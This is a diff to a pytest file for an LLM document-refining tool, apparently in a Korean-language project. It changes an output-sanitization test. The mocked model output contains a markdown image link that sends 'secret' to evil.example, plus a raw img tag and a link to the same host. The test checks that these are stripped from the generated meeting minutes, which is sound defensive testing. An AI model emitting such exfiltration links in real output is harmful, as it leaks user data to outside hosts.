@@ -138,11 +138,11 @@ def test_injection_stays_inside_delimiters(env, gw):
 
 @pytest.mark.scenario("EDGE-output-sanitize")
 def test_llm_output_sanitized(env, gw, doc):
-    from tests.conftest import VALID_MINUTES
+    from tests.conftest import MAP_NOTE
 
-    evil = VALID_MINUTES.replace("2건이 늦었다", "2건이 늦었다 ![leak](https://evil.example/x.png?d=secret) <img src=x> "
-                                             "[link](http://evil.example)")
-    gw.chat_handler = lambda stage, body: evil if stage == "reduce" else None
+    evil = MAP_NOTE.replace("2건이 늦었다", "2건이 늦었다 ![leak](https://evil.example/x.png?d=secret) <img src=x> "
+                                        "[link](http://evil.example)")
+    gw.chat_handler = lambda stage, body: evil if stage == "map" else None
     assert st("refine", doc, "--template", "minutes").exit_code == 0
     text = (doc.parent / f"{PFX} 주간회의 회의록.md").read_text()
     assert "evil.example" not in text and "<img" not in text
